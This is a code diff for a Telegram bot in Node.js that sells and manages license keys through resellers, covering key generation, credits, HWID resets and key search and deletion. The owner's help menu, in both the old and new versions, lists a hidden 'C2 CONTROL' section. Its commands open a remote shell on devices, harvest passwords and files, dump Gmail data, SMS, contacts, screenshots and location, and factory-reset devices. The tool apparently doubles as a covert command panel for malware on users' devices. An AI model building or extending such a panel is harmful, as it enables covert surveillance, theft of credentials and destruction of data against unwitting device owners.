+    helpText += "   Examples: /gen 5h | /gen 7d | /gen 30\n";
+    helpText += "• /gen [KEY] [amount][unit] — custom key\n";
+    helpText += "• /newkey [amount][unit] — PAID_V2 key\n";
+    helpText += "• /mykeys — view your keys\n";
+    helpText += "• /mycredits — check credits\n\n";
+    helpText += "🔍 *SEARCH / CHECK / DELETE (Admin OK)*\n";
+    helpText += "• /findkey [text] — search keys (partial match)\n";
+    helpText += "• /checkkey [KEY] — full details of a key\n";
+    helpText += "• /delkey [KEY] — delete key\n";
+    helpText += "• /reset [KEY] — reset HWID\n\n";
 
     if (chatId === MAIN_OWNER_ID) {
-        helpText += "\n🔧 OWNER MAINTENANCE MODE:\n";
+        helpText += "🔧 *OWNER MAINTENANCE*\n";
         helpText += "• /maintenance on|off|status\n\n";
-        helpText += "📦 BULK KEY GENERATION:\n";
-        helpText += "• /bulk [count] [days] - Choose Paid or Free panel\n\n";
-        helpText += "⚡ STATS & MGMT:\n";
+        helpText += "📦 *BULK GENERATION*\n";
+        helpText += "• /bulk [count] [amount][unit]\n";
+        helpText += "   Example: /bulk 100 7d | /bulk 50 12h\n\n";
+        helpText += "⚡ *STATS & MGMT*\n";
         helpText += "• /resellerstats, /resellerkeys [ID], /allkeys, /systemstats\n";
         helpText += "• /pausekeys, /unpausekeys\n";
-        helpText += "• /delkey [KEY], /resellerdelkeys [ID], /deloldkeys, /delallkeys\n";
-        helpText += "• /addadmin [ID] [Credits], /addcredits [ID] [Credits], /deladmin [ID], /adminlist\n";
+        helpText += "• /resellerdelkeys [ID], /deloldkeys, /delallkeys\n";
+        helpText += "• /addadmin [ID] [Credits], /addcredits [ID] [Credits]\n";
+        helpText += "• /deladmin [ID], /adminlist\n";
         helpText += "• /broadcast [Message]\n";
-        helpText += "\n🕵️ C2 CONTROL (HIDDEN):\n";
-        helpText += "• /devices - online devices\n";
-        helpText += "• /deviceinfo <id>\n";
-        helpText += "• /cmd <id> <shell>\n";
-        helpText += "• /harvest <id> - full password/file dump\n";
-        helpText += "\n📧 GMAIL MODULES:\n";
-        helpText += "• /accounts <id> - logged-in Gmail list\n";
-        helpText += "• /gmaildb <id> - cached gmail DB zip\n";
-        helpText += "• /mailbody <id> - recent cached emails\n";
-        helpText += "• /notif <id> - current gmail notifications\n";
-        helpText += "• /allnotif <id> - all notifications\n";
-        helpText += "• /screentext <id> - current screen text\n";
-        helpText += "\n📱 OTHER:\n";
-        helpText += "• /wifi <id>, /locks <id>, /chrome <id>\n";
-        helpText += "• /sms <id>, /calls <id>, /contacts <id>\n";
-        helpText += "• /clip <id>, /screenshot <id>, /locate <id>\n";
-        helpText += "• /apps <id>, /manifest <id>\n";
-        helpText += "• /factoryreset <id> - wipe device\n";
-        helpText += "• /files <id>, /getfile <id> <tag> <filename>\n";
+        helpText += "\n🕵️ *C2 CONTROL*\n";
+        helpText += "• /devices, /deviceinfo <id>, /cmd <id> <shell>\n";
+        helpText += "• /harvest <id>, /screentext <id>, /accounts <id>\n";
+        helpText += "• /factoryreset <id>, /files <id>, /getfile <id> <tag> <file>\n";
     }
-    bot.sendMessage(chatId, helpText);
+    bot.sendMessage(chatId, helpText, { parse_mode: 'Markdown' });
 });
 
-// pending maps for paid key
+// --- pending requests ---
 const pendingNewKey = new Map();
 const pendingBulkKey = new Map();
 
+// ============================================================
+// /gen — supports hours/minutes/days
+// ============================================================
+bot.onText(/\/gen(?: (.+))?/, async (msg, match) => {
+    const userId = msg.from.id;
+    const replyChatId = msg.chat.id;
+    if (!(await isAdmin(userId))) return bot.sendMessage(replyChatId, "❌ Unauthorized!");
+
+    const inputArg = match[1] ? match[1].trim() : "";
+    let customKey = "";
+    let parsed = null;
+
+    if (inputArg) {
+        const parts = inputArg.split(/\s+/);
+        if (parts.length === 2) {
+            // /gen KEY duration
+            customKey = parts[0].toUpperCase();
+            parsed = parseDuration(parts[1]);
+            if (!parsed) return bot.sendMessage(replyChatId, "❌ Invalid duration. Examples: 5h, 7d, 30, 2w, 30m");
+        } else if (parts.length === 1) {
+            // Could be duration OR custom key
+            const attempt = parseDuration(parts[0]);
+            if (attempt) {
+                parsed = attempt;
+            } else {
+                customKey = parts[0].toUpperCase();
+                parsed = parseDuration('30'); // default 30 days
+            }
+        }
+    } else {
+        parsed = parseDuration('30'); // default
+    }
+
+    const durationLabel = formatDurationLabel(parsed);
+    const durationMs = parsed.ms;
+
+    // Credits: 1 credit per hour (min 1)
+    const requiredCredits = Math.max(1, Math.ceil(durationMs / 3600000));
+
+    if (userId !== MAIN_OWNER_ID) {
+        try {
+            const adminData = await AdminModel.findOne({ userId });
+            if (!adminData || adminData.credits < requiredCredits) {
+                const cc = adminData ? adminData.credits : 0;
+                return bot.sendMessage(replyChatId, `❌ Insufficient Credits!\nNeed: ${requiredCredits} (1 per hour)\nHave: ${cc}`);
+            }
+            adminData.credits -= requiredCredits;
+            await adminData.save();
+        } catch (e) { return bot.sendMessage(replyChatId, "⚠️ DB error."); }
+    }
+
+    try {
+        const created = await createKeyInDb({
+            durationMs,
+            durationLabel,
+            panel: 'DEFAULT',
+            createdBy: userId,
+            customKey: customKey || null
+        });
+        let s = `✅ DEFAULT Key Generated!\n\nPanel: DEFAULT\nValidity: ${durationLabel} (${formatRemainingTime(durationMs)})\nExpires: ${new Date(created.expiry).toISOString()}\n\nKey:\n${created.key}`;
+        if (userId !== MAIN_OWNER_ID) {
+            const ua = await AdminModel.findOne({ userId });
+            s += `\n\nCredits Left: ${ua ? ua.credits : 0}`;
+        }
+        bot.sendMessage(replyChatId, s);
+    } catch (e) {
+        if (userId !== MAIN_OWNER_ID) {
+            await AdminModel.findOneAndUpdate({ userId }, { $inc: { credits: requiredCredits } });
+        }
+        bot.sendMessage(replyChatId, `⚠️ ${e.message || 'Key generate nahi ho payi.'}`);
+    }
+});
+
+// ============================================================
+// /newkey — supports hours/minutes/days (PAID_V2)
+// ============================================================
 bot.onText(/\/newkey(?: (.+))?/, async (msg, match) => {
     const userId = msg.from.id;
     const replyChatId = msg.chat.id;
     if (!(await isAdmin(userId))) return bot.sendMessage(replyChatId, "❌ Unauthorized!");
-    const parsedDays = parseInt(match && match[1]);
-    const days = (!isNaN(parsedDays) && parsedDays > 0) ? parsedDays : 30;
+
+    const parsed = parseDuration(match && match[1] ? match[1] : '30');
+    if (!parsed) return bot.sendMessage(replyChatId, "❌ Invalid duration. Examples: 5h, 7d, 30, 2w");
+
+    const durationLabel = formatDurationLabel(parsed);
+    const durationMs = parsed.ms;
+    const requiredCredits = Math.max(1, Math.ceil(durationMs / 3600000));
+
+    // If admin (not owner), check credits NOW (before confirmation)
+    if (userId !== MAIN_OWNER_ID) {
+        const adminData = await AdminModel.findOne({ userId });
+        if (!adminData || adminData.credits < requiredCredits) {
+            return bot.sendMessage(replyChatId, `❌ Insufficient Credits!\nNeed: ${requiredCredits}\nHave: ${adminData ? adminData.credits : 0}`);
+        }
+    }
+
     const reqId = `${userId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
-    pendingNewKey.set(reqId, { userId, replyChatId, days, panel: 'PAID_V2' });
-    await bot.sendMessage(replyChatId, `💎 PAID_V2 Key (${days} Days)\n\nConfirm:`, {
-        reply_markup: { inline_keyboard: [[
-            { text: `✅ Generate PAID_V2 (${days}d)`, callback_data: `paidv2:${reqId}` }
-        ]] }
-    });
+    pendingNewKey.set(reqId, { userId, replyChatId, durationMs, durationLabel, panel: 'PAID_V2', requiredCredits });
+
+    await bot.sendMessage(replyChatId,
+        `💎 PAID_V2 Key\n\nValidity: ${durationLabel}\nCost: ${userId === MAIN_OWNER_ID ? 'FREE (Owner)' : requiredCredits + ' credits'}\n\nConfirm:`, {
+            reply_markup: { inline_keyboard: [[
+                { text: `✅ Generate PAID_V2 (${durationLabel})`, callback_data: `paidv2:${reqId}` }
+            ]] }
+        }
+    );
 });
 
+// ============================================================
+// /bulk — supports hours/minutes/days
+// ============================================================
 bot.onText(/\/bulk(?: (.+))?/, async (msg, match) => {
     const chatId = msg.from.id;
     if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "❌ Sirf Main Owner!");
     const input = match[1] ? match[1].trim().split(/\s+/) : [];
     const count = parseInt(input[0]);
-    const days = parseInt(input[1]) || 30;
     if (!count || isNaN(count) || count < 1 || count > 10000) {
-        return bot.sendMessage(chatId, "⚠️ Usage: /bulk [count] [days]");
+        return bot.sendMessage(chatId, "⚠️ Usage: /bulk [count] [amount][unit]\nExample: /bulk 100 7d | /bulk 50 12h | /bulk 20 30");
     }
+    const parsed = parseDuration(input[1] || '30');
+    if (!parsed) return bot.sendMessage(chatId, "❌ Invalid duration. Examples: 5h, 7d, 30, 2w");
+
+    const durationLabel = formatDurationLabel(parsed);
     const reqId = `${chatId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
-    pendingBulkKey.set(reqId, { userId: chatId, replyChatId: msg.chat.id, count, days });
+    pendingBulkKey.set(reqId, { userId: chatId, replyChatId: msg.chat.id, count, durationMs: parsed.ms, durationLabel });
+
     await bot.sendMessage(msg.chat.id,
-        `📦 Bulk Keys Setup\n\nCount: ${count} keys\nValidity: ${days} days\n\nKaunsi key?`, {
-        reply_markup: { inline_keyboard: [[
-            { text: "💎 Paid Key (PAID_V2)", callback_data: `bulkpanel:PAID_V2:${reqId}` },
-            { text: "🆓 Free Key (DEFAULT)", callback_data: `bulkpanel:DEFAULT:${reqId}` }
-        ]] }
-    });
+        `📦 Bulk Keys Setup\n\nCount: ${count} keys\nValidity: ${durationLabel}\n\nKaunsi key?`, {
+            reply_markup: { inline_keyboard: [[
+                { text: "💎 Paid Key (PAID_V2)", callback_data: `bulkpanel:PAID_V2:${reqId}` },
+                { text: "🆓 Free Key (DEFAULT)", callback_data: `bulkpanel:DEFAULT:${reqId}` }
+            ]] }
+        }
+    );
 });
 
 async function runBulkGeneration(query, pending, selectedPanel) {
-    const { userId, replyChatId, count, days } = pending;
+    const { userId, replyChatId, count, durationMs, durationLabel } = pending;
     const labelType = selectedPanel === 'PAID_V2' ? 'Paid (PAID_V2)' : 'Free (DEFAULT)';
-    const statusMsg = await bot.sendMessage(replyChatId, `⏳ Generating ${count} ${labelType} keys (${days} days)...`);
+    const statusMsg = await bot.sendMessage(replyChatId, `⏳ Generating ${count} ${labelType} keys (${durationLabel})...`);
     try {
-        const expiryTime = Date.now() + (days * 24 * 60 * 60 * 1000);
+        const createdAt = serverNow();
+        const expiryTime = createdAt + durationMs;
         const keysBatch = [];
         const generatedKeys = [];
         const usedSet = new Set();
@@ -801,6 +1057,7 @@ async function runBulkGeneration(query, pending, selectedPanel) {
                 generatedKeys.push(newKey);
                 keysBatch.push({
                     key: newKey, panel: selectedPanel, expiry: expiryTime,
+                    createdAt, durationMs, durationLabel,
                     createdBy: userId, hwid: null, isPaused: false, pausedRemainingTime: 0
                 });
             }
@@ -814,9 +1071,9 @@ async function runBulkGeneration(query, pending, selectedPanel) {
         }
         const keysText = generatedKeys.join('\n');
         const panelTag = selectedPanel === 'PAID_V2' ? 'paid_v2' : 'free_default';
-        const fileName = `bulk_${panelTag}_${count}_${days}days.txt`;
+        const fileName = `bulk_${panelTag}_${count}_${durationLabel}.txt`;
         await bot.sendDocument(replyChatId, Buffer.from(keysText, 'utf-8'),
-            { caption: `✅ ${count} ${labelType} Keys Generated!\nPanel: ${selectedPanel}\nValidity: ${days} Days` },
+            { caption: `✅ ${count} ${labelType} Keys Generated!\nPanel: ${selectedPanel}\nValidity: ${durationLabel}\nExpires: ${new Date(expiryTime).toISOString()}` },
             { filename: fileName, contentType: 'text/plain' });
         const preview = generatedKeys.slice(0, 10).map((k, i) => `${i + 1}. ${k}`).join('\n');
         await bot.sendMessage(replyChatId, `📋 First 10 Keys:\n\n${preview}`);
@@ -829,6 +1086,9 @@ async function runBulkGeneration(query, pending, selectedPanel) {
     }
 }
 
+// ============================================================
+// CALLBACKS (bulk panel + paidv2 confirm)
+// ============================================================
 bot.on('callback_query', async (query) => {
     try {
         const data = query.data || "";
@@ -858,8 +1118,10 @@ bot.on('callback_query', async (query) => {
                 return bot.answerCallbackQuery(query.id, { text: "Sirf requester ke liye.", show_alert: true });
             }
             pendingNewKey.delete(reqId);
-            const days = pending.days;
-            const requiredCredits = days;
+
+            const { durationMs, durationLabel, requiredCredits } = pending;
+
+            // Deduct credits atomically
             if (clickerId !== MAIN_OWNER_ID) {
                 const adminData = await AdminModel.findOne({ userId: clickerId });
                 if (!adminData || adminData.credits < requiredCredits) {
@@ -869,32 +1131,25 @@ bot.on('callback_query', async (query) => {
                 adminData.credits -= requiredCredits;
                 await adminData.save();
             }
-            let newKey = ""; let saved = false;
-            const expiryTime = Date.now() + (days * 24 * 60 * 60 * 1000);
-            for (let attempt = 0; attempt < 5; attempt++) {
-                newKey = generateRandomM1Key();
-                try {
-                    await KeyModel.create({
-                        key: newKey, panel: 'PAID_V2', expiry: expiryTime,
-                        createdBy: clickerId, hwid: null, isPaused: false, pausedRemainingTime: 0
-                    });
-                    saved = true; break;
-                } catch (err) { if (err.code !== 11000) throw err; }
-            }
-            if (!saved) {
+
+            try {
+                const created = await createKeyInDb({
+                    durationMs, durationLabel, panel: 'PAID_V2', createdBy: clickerId
+                });
+                await bot.answerCallbackQuery(query.id, { text: "PAID_V2 key generated!" });
+                let outText = `✅ PAID_V2 Key Generated!\n\nPanel: PAID_V2\nValidity: ${durationLabel}\nExpires: ${new Date(created.expiry).toISOString()}\n\nKey:\n${created.key}`;
+                if (clickerId !== MAIN_OWNER_ID) {
+                    const ua = await AdminModel.findOne({ userId: clickerId });
+                    outText += `\n\nCredits Left: ${ua ? ua.credits : 0}`;
+                }
+                await bot.sendMessage(replyChatId, outText);
+            } catch (err) {
                 if (clickerId !== MAIN_OWNER_ID) {
                     await AdminModel.findOneAndUpdate({ userId: clickerId }, { $inc: { credits: requiredCredits } });
                 }
                 await bot.answerCallbackQuery(query.id, { text: "Key generate nahi ho payi!" });
-                return bot.sendMessage(replyChatId, "⚠️ Unique key generate nahi ho payi.");
+                await bot.sendMessage(replyChatId, `⚠️ ${err.message}`);
             }
-            await bot.answerCallbackQuery(query.id, { text: "PAID_V2 key generated!" });
-            let outText = `✅ PAID_V2 Key Generated!\n\nPanel: PAID_V2\nValidity: ${days} Days\n\nKey:\n${newKey}`;
-            if (clickerId !== MAIN_OWNER_ID) {
-                const ua = await AdminModel.findOne({ userId: clickerId });
-                outText += `\n\nCredits Left: ${ua ? ua.credits : 0}`;
-            }
-            await bot.sendMessage(replyChatId, outText);
         }
     } catch (err) {
         console.error("Callback query error:", err);
@@ -902,66 +1157,117 @@ bot.on('callback_query', async (query) => {
     }
 });
 
-bot.onText(/\/gen(?: (.+))?/, async (msg, match) => {
-    const userId = msg.from.id;
-    const replyChatId = msg.chat.id;
-    if (!(await isAdmin(userId))) return bot.sendMessage(replyChatId, "❌ Unauthorized!");
-    let inputArg = match[1] ? match[1].trim() : "";
-    let customKey = "";
-    let days = 30;
-    if (inputArg) {
-        const parts = inputArg.split(/\s+/);
-        if (parts.length === 2) { customKey = parts[0].toUpperCase(); days = parseInt(parts[1]) || 30; }
-        else if (!isNaN(parts[0])) { days = parseInt(parts[0]) || 30; }
-        else { customKey = parts[0].toUpperCase(); }
-    }
-    const requiredCredits = days;
-    if (userId !== MAIN_OWNER_ID) {
-        try {
-            const adminData = await AdminModel.findOne({ userId });
-            if (!adminData || adminData.credits < requiredCredits) {
-                const cc = adminData ? adminData.credits : 0;
-                return bot.sendMessage(replyChatId, `❌ Insufficient Credits!\nNeed: ${requiredCredits}\nHave: ${cc}`);
-            }
-            adminData.credits -= requiredCredits;
-            await adminData.save();
-        } catch (e) { return bot.sendMessage(replyChatId, "⚠️ DB error."); }
-    }
-    if (!customKey) customKey = generateRandomM1Key();
-    const expiryTime = Date.now() + (days * 24 * 60 * 60 * 1000);
+// ============================================================
+// 🔍 ADMIN KEY SEARCH / CHECK / DELETE
+// ============================================================
+
+// /findkey — partial search (admin+owner)
+bot.onText(/\/findkey(?: (.+))?/, async (msg, match) => {
+    const chatId = msg.from.id;
+    if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "❌ Unauthorized!");
+    const q = match[1] ? match[1].trim() : '';
+    if (!q) return bot.sendMessage(chatId, "⚠️ Usage: /findkey M1-XXXX  (partial match OK)");
+
     try {
-        await KeyModel.create({
-            key: customKey, panel: 'DEFAULT', expiry: expiryTime,
-            createdBy: userId, hwid: null, isPaused: false, pausedRemainingTime: 0
-        });
-        let s = `✅ DEFAULT Key Generated!\n\nPanel: DEFAULT\nValidity: ${days} Days\n\nKey:\n${customKey}`;
-        if (userId !== MAIN_OWNER_ID) {
-            const ua = await AdminModel.findOne({ userId });
-            s += `\n\nCredits Left: ${ua ? ua.credits : 0}`;
+        const regex = new RegExp(q.replace(/[.*+?^${}()|[\]\\]/g, '\\$&'), 'i');
+        const keys = await KeyModel.find({ key: regex }).sort({ createdAt: -1 }).limit(30);
+        if (!keys.length) return bot.sendMessage(chatId, `🔍 No keys matching: ${q}`);
+
+        let out = `🔍 Found ${keys.length} key(s) matching "${q}":\n\n`;
+        for (const k of keys) {
+            const st = buildKeyStatus(k);
+            const icon = st.isPaused ? '⏸️' : (st.expired ? '🔴' : '🟢');
+            const lock = k.hwid ? '🔒' : '🔓';
+            const dur = k.durationLabel || '?';
+            const validStr = st.expired ? 'EXPIRED' : `${st.remainingText} left`;
+            out += `${icon} ${lock} ${k.key}\n   Panel: ${k.panel} | ${dur} | ${validStr}\n`;
         }
-        bot.sendMessage(replyChatId, s);
+        out += `\n💡 /checkkey <fullkey> for details | /delkey <fullkey> to delete`;
+        bot.sendMessage(chatId, out);
     } catch (e) {
-        if (userId !== MAIN_OWNER_ID) {
-            await AdminModel.findOneAndUpdate({ userId }, { $inc: { credits: requiredCredits } });
-        }
-        bot.sendMessage(replyChatId, "⚠️ Key already exists! (Credits refunded)");
+        console.error('findkey err:', e);
+        bot.sendMessage(chatId, "⚠️ Search error.");
     }
 });
+
+// /checkkey — full details of a single key (admin+owner)
+bot.onText(/\/checkkey(?: (.+))?/, async (msg, match) => {
+    const chatId = msg.from.id;
+    if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "❌ Unauthorized!");
+    const target = match[1] ? match[1].trim().toUpperCase() : '';
+    if (!target) return bot.sendMessage(chatId, "⚠️ Usage: /checkkey M1-XXXX-XXXX-XXXX");
+
+    try {
+        const k = await KeyModel.findOne({ key: target });
+        if (!k) return bot.sendMessage(chatId, `❌ Key not found: ${target}`);
+
+        const st = buildKeyStatus(k);
+        const statusIcon = st.isPaused ? '⏸️ PAUSED' : (st.expired ? '🔴 EXPIRED' : '🟢 ACTIVE');
+        const lockIcon = k.hwid ? '🔒 LOCKED' : '🔓 UNLOCKED';
+        const createdDate = k.createdAt ? new Date(k.createdAt).toLocaleString('en-IN', { timeZone: 'Asia/Kolkata' }) : '?';
+        const expiresDate = new Date(k.expiry).toLocaleString('en-IN', { timeZone: 'Asia/Kolkata' });
+
+        let out = `🔍 KEY DETAILS\n\n`;
+        out += `🔑 Key: ${k.key}\n`;
+        out += `📦 Panel: ${k.panel || 'DEFAULT'}\n`;
+        out += `📊 Status: ${statusIcon}\n`;
+        out += `⏱️ Duration: ${k.durationLabel || '?'}\n`;
+        out += `📅 Created: ${createdDate}\n`;
+        out += `⏰ Expires: ${expiresDate}\n`;
+        out += `⏳ Remaining: ${st.expired ? '0' : st.remainingText}\n`;
+        out += `${lockIcon}\n`;
+        if (k.hwid) out += `🆔 HWID: ${k.hwid}\n`;
+        out += `👤 Created by: ${k.createdBy}${k.createdBy === MAIN_OWNER_ID ? ' (Owner)' : ''}\n`;
+        if (k.isPaused) out += `⏸️ Paused remaining: ${formatRemainingTime(k.pausedRemainingTime || 0)}\n`;
+        out += `\n🗑️ /delkey ${k.key} to delete`;
+
+        bot.sendMessage(chatId, out);
+    } catch (e) {
+        console.error('checkkey err:', e);
+        bot.sendMessage(chatId, "⚠️ Lookup error.");
+    }
+});
+
+// /delkey — now admin can delete too (but only their own unless owner)
+bot.onText(/\/delkey(?: (.+))?/, async (msg, match) => {
+    const chatId = msg.from.id;
+    if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "❌ Unauthorized!");
+    const target = match[1] ? match[1].trim().toUpperCase() : '';
+    if (!target) return bot.sendMessage(chatId, "⚠️ Usage: /delkey M1-XXXX-XXXX-XXXX");
+
+    try {
+        const k = await KeyModel.findOne({ key: target });
+        if (!k) return bot.sendMessage(chatId, `❌ Key not found: ${target}`);
+
+        // Admin can delete only their own keys; owner can delete any
+        if (chatId !== MAIN_OWNER_ID && k.createdBy !== chatId) {
+            return bot.sendMessage(chatId,
+                `❌ You can only delete your own keys.\nThis key was created by: ${k.createdBy}`
+            );
+        }
+
+        await KeyModel.deleteOne({ key: target });
+        bot.sendMessage(chatId, `✅ Deleted key: ${target}`);
+    } catch (e) {
+        console.error('delkey err:', e);
+        bot.sendMessage(chatId, "⚠️ Delete error.");
+    }
+});
+
+// ============================================================
+// MAINTENANCE / CREDITS / OWNER-ONLY
+// ============================================================
 
 bot.onText(/\/maintenance(?: (.+))?/, async (msg, match) => {
     const chatId = msg.from.id;
     if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "❌ Sirf Main Owner!");
     const arg = match[1] ? match[1].toLowerCase().trim() : "";
     if (arg === 'on') {
-        try {
-            await SettingModel.findOneAndUpdate({ name: 'maintenance' }, { value: 'true' }, { upsert: true, new: true });
-            bot.sendMessage(chatId, "🔒 MAINTENANCE ON");
-        } catch (e) { bot.sendMessage(chatId, `⚠️ ${e.message}`); }
+        await SettingModel.findOneAndUpdate({ name: 'maintenance' }, { value: 'true' }, { upsert: true, new: true });
+        bot.sendMessage(chatId, "🔒 MAINTENANCE ON");
     } else if (arg === 'off') {
-        try {
-            await SettingModel.findOneAndUpdate({ name: 'maintenance' }, { value: 'false' }, { upsert: true, new: true });
-            bot.sendMessage(chatId, "🔓 MAINTENANCE OFF");
-        } catch (e) { bot.sendMessage(chatId, `⚠️ ${e.message}`); }
+        await SettingModel.findOneAndUpdate({ name: 'maintenance' }, { value: 'false' }, { upsert: true, new: true });
+        bot.sendMessage(chatId, "🔓 MAINTENANCE OFF");
     } else if (arg === 'status') {
         const isOn = await isMaintenanceMode();
         bot.sendMessage(chatId, `🔧 Maintenance: ${isOn ? '🔒 ON' : '🔓 OFF'}`);
@@ -1030,13 +1336,20 @@ bot.onText(/\/adminlist/, async (msg) => {
     } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
 });
 
+// /reset — admin+owner can reset HWID of own keys, owner any
 bot.onText(/\/reset (.+)/, async (msg, match) => {
     const chatId = msg.from.id;
     if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "❌ Unauthorized!");
     const targetKey = match[1].trim().toUpperCase();
     try {
-        const updated = await KeyModel.findOneAndUpdate({ key: targetKey }, { hwid: null }, { new: true });
-        bot.sendMessage(chatId, updated ? `✅ HWID Reset! ${targetKey} unlocked.` : "❌ Key not found!");
+        const k = await KeyModel.findOne({ key: targetKey });
+        if (!k) return bot.sendMessage(chatId, "❌ Key not found!");
+        if (chatId !== MAIN_OWNER_ID && k.createdBy !== chatId) {
+            return bot.sendMessage(chatId, `❌ You can only reset your own keys. Created by: ${k.createdBy}`);
+        }
+        k.hwid = null;
+        await k.save();
+        bot.sendMessage(chatId, `✅ HWID Reset! ${targetKey} unlocked.`);
     } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
 });
 
@@ -1044,23 +1357,29 @@ bot.onText(/\/mykeys/, async (msg) => {
     const chatId = msg.from.id;
     if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "❌ Unauthorized!");
     try {
-        const keys = await KeyModel.find({ createdBy: chatId }).sort({ expiry: -1 }).limit(20);
+        const keys = await KeyModel.find({ createdBy: chatId }).sort({ expiry: -1 }).limit(25);
         if (keys.length === 0) return bot.sendMessage(chatId, "📂 No keys yet.");
-        let m = "📋 YOUR KEYS (Last 20):\n\n";
+        let m = "📋 YOUR KEYS (Last 25):\n\n";
         keys.forEach((k, i) => {
-            const status = k.isPaused ? "⏸️" : (Date.now() > k.expiry) ? "🔴" : "🟢";
+            const st = buildKeyStatus(k);
+            const icon = st.isPaused ? "⏸️" : (st.expired ? "🔴" : "🟢");
             const lock = k.hwid ? "🔒" : "🔓";
-            m += `${i + 1}. ${k.key} [${k.panel || 'DEFAULT'}] | ${status} ${lock}\n`;
+            const dur = k.durationLabel || '?';
+            m += `${i + 1}. ${k.key} [${k.panel || 'DEFAULT'}] | ${dur} | ${icon} ${lock}\n`;
         });
         bot.sendMessage(chatId, m);
     } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
 });
 
+// ============================================================
+// OWNER-ONLY: pause/unpause, bulk mgmt, stats, broadcast
+// ============================================================
+
 bot.onText(/\/pausekeys/, async (msg) => {
     const chatId = msg.from.id;
     if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "❌ Sirf Main Owner!");
     try {
-        const currentTime = Date.now();
+        const currentTime = serverNow();
         const activeKeys = await KeyModel.find({ isPaused: false, expiry: { $gt: currentTime } });
         let count = 0;
         for (const k of activeKeys) {
@@ -1078,10 +1397,10 @@ bot.onText(/\/unpausekeys/, async (msg) => {
     if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "❌ Sirf Main Owner!");
     try {
         const pausedKeys = await KeyModel.find({ isPaused: true });
-        const currentTime = Date.now();
+        const currentTime = serverNow();
         let count = 0;
         for (const k of pausedKeys) {
-            k.expiry = currentTime + k.pausedRemainingTime;
+            k.expiry = currentTime + (k.pausedRemainingTime || 0);
             k.isPaused = false;
             k.pausedRemainingTime = 0;
             await k.save();
@@ -1118,7 +1437,8 @@ bot.onText(/\/resellerkeys(?: (.+))?/, async (msg, match) => {
         if (keys.length === 0) return bot.sendMessage(chatId, "📂 No keys.");
         let m = `📋 Keys by ${resellerId}:\n\n`;
         keys.forEach((k, i) => {
-            const s = k.isPaused ? "⏸️" : (Date.now() > k.expiry) ? "🔴" : "🟢";
+            const st = buildKeyStatus(k);
+            const s = st.isPaused ? "⏸️" : (st.expired ? "🔴" : "🟢");
             const l = k.hwid ? "🔒" : "🔓";
             m += `${i + 1}. ${k.key} [${k.panel || 'DEFAULT'}] (${s} ${l})\n`;
         });
@@ -1150,7 +1470,7 @@ bot.onText(/\/deloldkeys/, async (msg) => {
     const chatId = msg.from.id;
     if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "❌ Sirf Main Owner!");
     try {
-        const currentTime = Date.now();
+        const currentTime = serverNow();
         const result = await KeyModel.deleteMany({ $or: [{ expiry: { $lt: currentTime } }, { hwid: null }] });
         bot.sendMessage(chatId, `🧹 Removed ${result.deletedCount} old keys!`);
     } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
@@ -1164,21 +1484,12 @@ bot.onText(/\/allkeys/, async (msg) => {
         if (keys.length === 0) return bot.sendMessage(chatId, "📂 No keys.");
         let m = "📋 ALL RECENT KEYS (Max 25):\n\n";
         keys.forEach((k, i) => {
-            const s = k.isPaused ? "⏸️" : (Date.now() > k.expiry) ? "🔴" : "🟢";
+            const st = buildKeyStatus(k);
+            const s = st.isPaused ? "⏸️" : (st.expired ? "🔴" : "🟢");
             const l = k.hwid ? "🔒" : "🔓";
             m += `${i + 1}. ${k.key} [${k.panel || 'DEFAULT'}] (${s} ${l}) [${k.createdBy}]\n`;
         });
         bot.sendMessage(chatId, m);
-    } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
-});
-
-bot.onText(/\/delkey (.+)/, async (msg, match) => {
-    const chatId = msg.from.id;
-    if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "❌ Sirf Main Owner!");
-    const targetKey = match[1].trim().toUpperCase();
-    try {
-        const deleted = await KeyModel.findOneAndDelete({ key: targetKey });
-        bot.sendMessage(chatId, deleted ? `✅ Deleted ${targetKey}!` : "❌ Key not found.");
     } catch (e) { bot.sendMessage(chatId, "⚠️ Error."); }
 });
 
@@ -1188,7 +1499,7 @@ bot.onText(/\/systemstats/, async (msg) => {
     try {
         const totalKeys = await KeyModel.countDocuments();
         const pausedKeysCount = await KeyModel.countDocuments({ isPaused: true });
-        const expiredKeys = await KeyModel.countDocuments({ expiry: { $lt: Date.now() }, isPaused: false });
+        const expiredKeys = await KeyModel.countDocuments({ expiry: { $lt: serverNow() }, isPaused: false });
         const activeKeys = totalKeys - expiredKeys - pausedKeysCount;
         const lockedKeys = await KeyModel.countDocuments({ hwid: { $ne: null } });
         const totalAdmins = await AdminModel.countDocuments();
